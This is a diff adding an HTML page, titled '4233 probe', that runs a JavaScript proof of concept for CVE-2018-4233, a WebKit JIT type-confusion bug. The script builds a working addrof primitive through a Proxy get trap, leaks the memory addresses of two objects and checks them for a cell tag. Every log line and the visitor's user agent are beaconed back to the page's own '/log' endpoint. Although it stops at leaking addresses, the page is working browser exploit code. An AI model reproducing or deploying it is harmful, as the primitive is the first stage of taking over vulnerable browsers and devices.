@@ -1,0 +1,63 @@
+<!doctype html>
+<html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+<title>4233 probe</title>
+<style>body{background:#000;color:#eee;font:15px -apple-system,Helvetica;margin:12px}pre{white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<pre id="out">start</pre>
+<script>
+var out = document.getElementById('out');
+function log(s){ out.textContent += '\n' + s; try{ (new Image()).src='/log?d='+encodeURIComponent(s); }catch(e){} }
+window.onerror = function (m,u,l) { log('ONERROR ' + m + ' @' + l); return true; };
+
+// CVE-2018-4233 (saelo): DFG CreateThis does not model a Proxy get trap that
+// runs JS, so an argument's structure can change without a bailout.
+// Read-only probe: build addrof, then leak two objects and inspect the bits.
+var a = [13.37, 13.37];
+a[0] = {};
+
+function setupAddrof() {
+    function InfoLeaker(a) { this.address = a[0]; }
+    var trigger = false, leakme = null, arg = null;
+    var handler = { get: function (target, propname) {
+        if (trigger) arg[0] = leakme;
+        return target[propname];
+    }};
+    var InfoLeakerProxy = new Proxy(InfoLeaker, handler);
+    for (var i = 0; i < 100000; i++) new InfoLeakerProxy([1.1, 2.2, 3.3]);
+    trigger = true;
+    return function (obj) {
+        leakme = obj;
+        arg = [1.1, 1.1];
+        var o = new InfoLeakerProxy(arg);
+        return o.address;
+    };
+}
+
+function bits(d) {
+    var dv = new DataView(new ArrayBuffer(8));
+    dv.setFloat64(0, d);
+    var hi = dv.getUint32(0), lo = dv.getUint32(4), h = '';
+    for (var i = 0; i < 8; i++) h += ('0' + dv.getUint8(i).toString(16)).slice(-2);
+    return h + ' (hi=' + hi.toString(16) + ' lo=' + lo.toString(16) + ')';
+}
+
+function probe(tag) {
+    var leak;
+    try { leak = setupAddrof(); } catch (e) { log(tag + ' setup throw ' + e); return; }
+    log(tag + ' setup ok');
+    var o1 = {}, o2 = {};
+    var v1, v2;
+    try { v1 = leak(o1); } catch (e) { log(tag + ' leak1 throw ' + e); return; }
+    try { v2 = leak(o2); } catch (e) { log(tag + ' leak2 throw ' + e); return; }
+    log(tag + ' v1=' + (typeof v1) + ' ' + (typeof v1 === 'number' ? bits(v1) : String(v1)));
+    log(tag + ' v2=' + (typeof v2) + ' ' + (typeof v2 === 'number' ? bits(v2) : String(v2)));
+    var s1 = typeof v1 === 'number' ? bits(v1) : '';
+    log(tag + ' verdict=' + (s1.indexOf('hi=fffffffb') >= 0 ? 'CELLTAG' : 'no-celltag'));
+}
+
+log('ua ' + navigator.userAgent.slice(0, 70));
+probe('p1');
+log('done');
+</script>
+</body></html>
